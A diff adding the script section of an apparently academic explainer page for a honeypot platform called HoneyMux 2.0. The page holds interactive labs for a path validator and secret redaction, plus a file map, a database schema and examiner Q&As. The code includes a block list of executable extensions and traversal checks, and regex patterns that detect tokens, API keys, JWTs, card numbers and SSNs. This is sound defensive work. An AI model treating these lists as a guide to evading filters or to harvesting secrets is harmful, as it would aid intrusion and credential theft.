+    document.getElementById('verifyBtn').addEventListener('click', verifyChain);
+    document.getElementById('resetChainBtn').addEventListener('click', initChain);
+
+    /* ---------- 08: BAIT PATH VALIDATOR LAB ---------- */
+    const BLOCKED_EXT = /\.(exe|dll|bat|cmd|sh|bash|zsh|ps1|msi|scr|com|jar|war|py|rb|pl|cgi|so|dylib)$/i;
+    function evalBaitPath() {
+      const t = (document.getElementById('baitPathInput').value || '').trim();
+      const box = document.getElementById('baitPathResult');
+      let err = '';
+      if (!t) err = 'Resource path is required.';
+      else if (!t.startsWith('/')) err = 'Must start with "/".';
+      else if (t.includes('..') || t.includes('\\') || t.includes('\0')) err = 'Path traversal sequences and backslashes are blocked.';
+      else if (t.includes('?') || t.includes('#')) err = 'Query strings and fragments are not allowed.';
+      else if (t.length > 96) err = 'Must be 96 characters or fewer.';
+      else if (!/^\/[a-zA-Z0-9._\-/]+$/.test(t)) err = 'Use only letters, numbers, dots, hyphens, underscores, and slashes.';
+      else if (t.includes('//')) err = 'Consecutive slashes are not allowed.';
+      else if (BLOCKED_EXT.test(t)) err = 'Executable or server-script extensions are blocked for safety.';
+      box.innerHTML = err
+        ? `<div class="status-text bad">REJECTED</div><div style="font-size:12px;color:var(--muted);">${err}</div>`
+        : `<div class="status-text ok">VALID SAFE PATH</div><div class="mono" style="font-size:11.6px;color:var(--text-bright);">Normalized: ${t}</div>`;
+    }
+    document.getElementById('baitPathInput').addEventListener('input', evalBaitPath);
+
+    /* ---------- 09: LIVE SECRET REDACTION LAB ---------- */
+    const SECRET_PATTERNS = [
+      [/Bearer\s+[A-Za-z0-9\-._~+/]+=*/gi, 'Bearer [REDACTED]'],
+      [/aegis_[A-Za-z0-9_\-]{12,}/g, 'aegis_[REDACTED]'],
+      [/AIza[0-9A-Za-z_\-]{20,}/g, 'AIza[REDACTED]'],
+      [/sk-[A-Za-z0-9_\-]{16,}/g, 'sk-[REDACTED]'],
+      [/(password|passwd|pwd|secret|token|api_key)=([^&\s;"']+)/gi, '$1=[REDACTED]'],
+      [/(password|passwd|pwd|secret|token|api_key)\s*[:=]\s*["']?[^"'\s,;]+/gi, '$1: [REDACTED]'],
+      [/\b(?:\d[ -]*?){13,16}\b/g, '[REDACTED_CARD]'],
+      [/\b\d{3}-\d{2}-\d{4}\b/g, '[REDACTED_SSN]'],
+      [/eyJ[A-Za-z0-9_\-]+\.eyJ[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+/g, '[REDACTED_JWT]'],
+    ];
+    function evalRedaction() {
+      let out = document.getElementById('redactInput').value || '';
+      SECRET_PATTERNS.forEach(([re, rep]) => { out = out.replace(re, rep); });
+      out = out.replace(/[\x00-\x08\x0B\x0C\x0E-\x1F\x7F]/g, '');
+      document.getElementById('redactOutput').textContent = out;
+    }
+    document.getElementById('redactInput').addEventListener('input', evalRedaction);
+
+    /* ---------- 10: CODEBASE EXPLORER ---------- */
+    const FILES = [
+      { path: 'server.ts', layer: 'Backend API', role: 'Express entry point, mounts Vite dev middleware, /downloads (?dl=1), /trap, /novacampus, /api.' },
+      { path: 'src/server/routes/api.ts', layer: 'Backend API', role: 'Core v1 REST endpoints (websites, overview, policy, ML, audit, evaluation, ingestion).' },
+      { path: 'src/server/routes/v2Api.ts', layer: 'HoneyMux 2.0', role: 'Authenticated HoneyMux 2.0 API for incidents, baits, and replays.' },
+      { path: 'src/server/routes/traps.ts', layer: 'Backend API', role: 'Controlled public canary probe endpoints (/trap/*).' },
+      { path: 'src/server/routes/novacampusPreview.ts', layer: 'NovaCampus', role: 'Live preview mount at /novacampus/ feeding events straight into HoneyMux.' },
+      { path: 'src/db/schema.ts', layer: 'Backend API', role: 'All 22 Drizzle PostgreSQL table definitions (13 v1 + 9 v2).' },
+      { path: 'src/engine/eventCollector.ts', layer: 'ML & Policy Engine', role: '9 exploit regexes, CSRF/DoS checks, 4 command families, strict UTC check.' },
+      { path: 'src/engine/sessionManager.ts', layer: 'ML & Policy Engine', role: 'Inactivity-window session grouping scoped per website.' },
+      { path: 'src/engine/featureExtractor.ts', layer: 'ML & Policy Engine', role: '12 ML features, 60s peak rate, DoS (100 rpm) & IDOR (3 increasing IDs) detectors.' },
+      { path: 'src/engine/behaviourProfiler.ts', layer: 'ML & Policy Engine', role: 'Rule baseline, LogReg, or GBDT stage profiling with OOD fallback.' },
+      { path: 'src/engine/mlModel.ts', layer: 'ML & Policy Engine', role: 'Mulberry32 PRNG, 14% hard cases, LogReg/GBDT training, K-Means OOD distance.' },
+      { path: 'src/engine/csvTrainer.ts', layer: 'ML & Policy Engine', role: 'Trains custom ML models from uploaded labeled CSV datasets.' },
+      { path: 'src/engine/selectionPolicy.ts', layer: 'ML & Policy Engine', role: 'Safety gates (incl. Scope Gate 5.6 & CPU/RAM caps) before w1·B+w2·C+w3·T−w4·K.' },
+      { path: 'src/engine/consistencyEngine.ts', layer: 'ML & Policy Engine', role: '6 drift/realism checks, Ubuntu/OpenSSH banners, 4 canary markers.' },
+      { path: 'src/engine/auditLogger.ts', layer: 'ML & Policy Engine', role: 'Canonical sorted-key SHA-256 chain creation, verification, tamper self-test.' },
+      { path: 'src/engine/evaluator.ts', layer: 'ML & Policy Engine', role: 'Disjoint validation/test splits with Wilson 95% confidence intervals.' },
+      { path: 'src/server/services/v2PipelineService.ts', layer: 'HoneyMux 2.0', role: '6h correlation window, 30-min sha256 session IDs, HM-1001+ incident creation.' },
+      { path: 'src/server/services/storyEngine.ts', layer: 'HoneyMux 2.0', role: 'Layer 1 deterministic summary with Observed/Inferred/Unknown separation.' },
+      { path: 'src/server/services/geminiService.ts', layer: 'HoneyMux 2.0', role: 'Optional Layer 2 AI rewrite strictly over sanitized evidence.' },
+      { path: 'src/server/services/baitService.ts', layer: 'HoneyMux 2.0', role: '6 ready-made templates, custom baits, sync feed, soft-retire history.' },
+      { path: 'src/server/services/replayService.ts', layer: 'HoneyMux 2.0', role: 'Level 1/2/3 offline replay and buildSafeSnapshotElements().' },
+      { path: 'src/server/services/redaction.ts', layer: 'HoneyMux 2.0', role: 'Secret redaction regexes, path traversal & executable extension blockers.' },
+      { path: 'src/components/OverviewView.tsx', layer: 'Frontend', role: 'Command Center dashboard with KPI rings, topology map, recent stories.' },
+      { path: 'src/components/AttackStoriesView.tsx', layer: 'Frontend', role: 'Incident search/filters, narrative reader, notes, exports.' },
+      { path: 'src/components/BaitStudioView.tsx', layer: 'Frontend', role: 'Template wizard, custom creation, status toggles, hit history.' },
+      { path: 'src/components/AttackReplayView.tsx', layer: 'Frontend', role: 'Offline timeline player and browser-like reconstruction.' },
+      { path: 'src/components/WebsitesView.tsx', layer: 'Frontend', role: 'Connected sites, X-Aegis-Key setup, NovaCampus preview/download card.' },
+      { path: 'novacampus-portal/server.js', layer: 'NovaCampus', role: 'Standalone Express server (port 4000) with telemetry & dynamic bait sync.' },
+      { path: 'novacampus-portal/public/app.js', layer: 'NovaCampus', role: 'Realistic university portal frontend (courses, labs, events, portal login).' },
+    ];
+    const FILE_LAYERS = ['All', 'Frontend', 'Backend API', 'ML & Policy Engine', 'HoneyMux 2.0', 'NovaCampus'];
+    let activeLayer = 'All';
+    function renderFiles() {
+      const tabs = document.getElementById('fileFilterTabs'); tabs.innerHTML = '';
+      FILE_LAYERS.forEach((l) => {
+        const b = document.createElement('button'); b.type = 'button'; b.className = 'tab-btn' + (l === activeLayer ? ' active' : '');
+        b.textContent = l; b.onclick = () => { activeLayer = l; renderFiles(); }; tabs.appendChild(b);
+      });
+      const tb = document.getElementById('fileTableBody'); tb.innerHTML = '';
+      FILES.filter((f) => activeLayer === 'All' || f.layer === activeLayer).forEach((f) => {
+        tb.innerHTML += `<tr><td class="mono" style="font-size:11.6px;color:var(--teal);white-space:nowrap;">${f.path}</td><td style="font-size:11.8px;color:var(--sky);white-space:nowrap;">${f.layer}</td><td>${f.role}</td></tr>`;
+      });
+    }
+
+    /* ---------- 11: 22-TABLE SCHEMA ---------- */
+    const TABLES = [
+      { name: 'users', v: 'v1', desc: 'Google OIDC profiles and assigned roles.' },
+      { name: 'allowed_operators', v: 'v1', desc: 'Strict email allowlist gating HoneyMux access.' },
+      { name: 'websites', v: 'v1', desc: 'Target sites, hashed X-Aegis-Key, health, counts.' },
+      { name: 'context_history', v: 'v1', desc: 'Versioned zone, CPU/RAM, and decoy snapshots.' },
+      { name: 'policy_configs', v: 'v1', desc: 'Active weights w1–w4, profiler & execution modes.' },
+      { name: 'ml_models', v: 'v1', desc: 'Saved LogReg/GBDT bundles, metrics, importances.' },
+      { name: 'events', v: 'v1', desc: 'Single source of truth for redacted telemetry.' },
+      { name: 'selection_decisions', v: 'v1', desc: 'SHA-256 chained decoy selection records.' },
+      { name: 'security_alerts', v: 'v1', desc: 'Raised anomaly and threshold alerts.' },
+      { name: 'decoy_interactions', v: 'v1', desc: 'Interactions recorded against core decoys.' },
+      { name: 'consistency_checks', v: 'v1', desc: '6-control drift and isolation audit history.' },
+      { name: 'self_audit_runs', v: 'v1', desc: 'Audit chain verification & tamper self-tests.' },
+      { name: 'evaluation_runs', v: 'v1', desc: 'Benchmark suites with Wilson 95% CI.' },
+      { name: 'session_history', v: 'v2', desc: '30-min bucketed pseudonymized sessions per site.' },
+      { name: 'incidents', v: 'v2', desc: 'HM-1001+ Attack Stories, severity, status.' },
+      { name: 'incident_events', v: 'v2', desc: 'Join linking incidents to source events.' },
+      { name: 'investigation_notes', v: 'v2', desc: 'Timestamped analyst notes on incidents.' },
+      { name: 'ai_explanations', v: 'v2', desc: 'Stored deterministic/Gemini summaries & refs.' },
+      { name: 'bait_assets', v: 'v2', desc: 'Bait Studio assets, paths, status, triggers.' },
+      { name: 'bait_interactions', v: 'v2', desc: 'Canary hits kept permanently after soft-retire.' },
+      { name: 'replay_events', v: 'v2', desc: 'Ordered redacted Attack Replay frames.' },
+      { name: 'replay_snapshots', v: 'v2', desc: 'Optional Level 3 sanitized UI block snapshots.' },
+    ];
+    let activeSchema = 'all';
+    function renderSchema() {
+      const grid = document.getElementById('schemaGrid'); grid.innerHTML = '';
+      TABLES.filter((t) => activeSchema === 'all' || t.v === activeSchema).forEach((t) => {
+        grid.innerHTML += `<div class="schema-card ${t.v}"><div style="display:flex;justify-content:space-between;align-items:center;"><span class="schema-name">${t.name}</span><span class="schema-tag">${t.v === 'v1' ? 'Core v1' : 'HoneyMux 2.0'}</span></div><div class="schema-desc">${t.desc}</div></div>`;
+      });
+    }
+    document.querySelectorAll('#schemaFilterTabs .tab-btn').forEach((btn) => btn.addEventListener('click', () => {
+      activeSchema = btn.dataset.schema;
+      document.querySelectorAll('#schemaFilterTabs .tab-btn').forEach((b) => b.classList.toggle('active', b === btn));
+      renderSchema();
+    }));
+
+    /* ---------- 12: 10 DEEP EXAMINER Q&As ---------- */
+    const QA = [
+      { q: '1. What is the single biggest novelty of HoneyMux 2.0 for a research paper?', a: 'It unifies four pillars usually built separately: (1) ML-guided multi-tier decoy selection with hard safety/resource gates before scoring, (2) self-auditing canonical SHA-256 hash chaining + 6-control drift detection, (3) deterministic-first Attack Stories with Observed/Inferred/Unknown separation, and (4) offline structured Attack Replay linked to dynamic Bait Studio assets—all evaluated on disjoint splits with Wilson 95% confidence intervals.' },
+      { q: '2. Why not let the LLM decide whether traffic is malicious?', a: 'Because LLMs can hallucinate facts or be prompt-injected by attacker payloads. Detection and correlation are 100% deterministic (rules + ML over 12 numerical features). Gemini only rewrites sanitized evidence into clear prose and falls back automatically to Layer 1 rules if unavailable.' },
+      { q: '3. How do you prevent data leakage in feature engineering and ML evaluation?', a: 'First, peak window_events_per_min uses a two-pointer sliding 60s window restricted to timestamps ≤ the current event. Second, evaluator.ts separates disjoint validation families (weight tuning only) from held-out test families. Third, mlModel.ts injects 14% hard overlapping edge cases so results aren\'t artificially 100%.' },
+      { q: '4. What guarantees high-interaction KVM never melts the host or allows pivoting?', a: 'Gate-before-scoring in selectionPolicy.ts: unapproved high-interaction decoys fail GATE_SCOPE_5_6_DENY; host CPU > 75% triggers GATE_HIGH_TIER_CPU_CAP; CPU > 85% or RAM > 90% blocks both medium and high tiers via GATE_RESOURCE_CAP; and strict_egress_deny blocks any decoy without egress_isolated=true.' },
+      { q: '5. Why does auditLogger.ts sort JSON keys recursively before SHA-256?', a: 'PostgreSQL jsonb does not preserve key insertion order across read/write cycles. Without canonicalizeValue() sorting keys recursively, re-reading a completely untouched row would compute a different hash and trigger false tamper alerts.' },
+      { q: '6. How do you stop attackers from fingerprinting your decoys?', a: 'consistencyEngine.ts continuously checks 6 controls: Ubuntu 22.04 / OpenSSH 8.9 banner coherence, zone/service topology realism, unique canary markers + persistent HMAC salt, strict egress isolation, context freshness, and clean rollback snapshot readiness.' },
+      { q: '7. Why merge incidents within a 6-hour same-site, same-pseudonym window?', a: 'Creating one incident per raw log causes alert fatigue. Merging strictly by website + pseudonym prevents leaking data across sites or blindly merging distinct users behind a shared NAT/university IP.' },
+      { q: '8. Does adding any URL to HoneyMux automatically plant traps there?', a: 'No—that would be impossible without unauthorized access. A target site must run an authorized integration sending telemetry to POST /api/ingest/site and pulling active baits from GET /api/baits/active using its per-site X-Aegis-Key. NovaCampus is our complete reference implementation.' },
+      { q: '9. How do you protect secrets and avoid turning Attack Replay into an attack tool?', a: 'redaction.ts strips passwords, Bearer tokens, JWTs, aegis_ keys, cards, and SSNs before DB persistence or AI calls. Attack Replay is strictly offline using typed buildSafeSnapshotElements() blocks—it never executes raw HTML or resends requests.' },
+      { q: '10. Why report Wilson 95% confidence intervals alongside accuracy?', a: 'On small/finite test suites, a bare percentage like "90%" hides uncertainty. Wilson intervals give honest binomial bounds (e.g., 72%–97%) that remain accurate even near 0% or 100%, which peer reviewers strongly appreciate.' },
+    ];
+    function renderQA() {
+      const wrap = document.getElementById('qaList'); wrap.innerHTML = '';
+      QA.forEach((item, idx) => {
+        const div = document.createElement('div'); div.className = 'qa-item' + (idx === 0 ? ' open' : '');
+        div.innerHTML = `<button type="button" class="qa-q"><span>${item.q}</span><span class="qa-chev">${idx === 0 ? '−' : '+'}</span></button><div class="qa-a">${item.a}</div>`;
+        div.querySelector('.qa-q').addEventListener('click', () => { const open = div.classList.toggle('open'); div.querySelector('.qa-chev').textContent = open ? '−' : '+'; });
+        wrap.appendChild(div);
+      });
+    }
+
+    renderNav(); renderPipeline(); evalRegexLab(); evaluatePolicyLab(); initChain(); evalBaitPath(); evalRedaction(); renderFiles(); renderSchema(); renderQA();
+  </script>
+</body>
+</html>
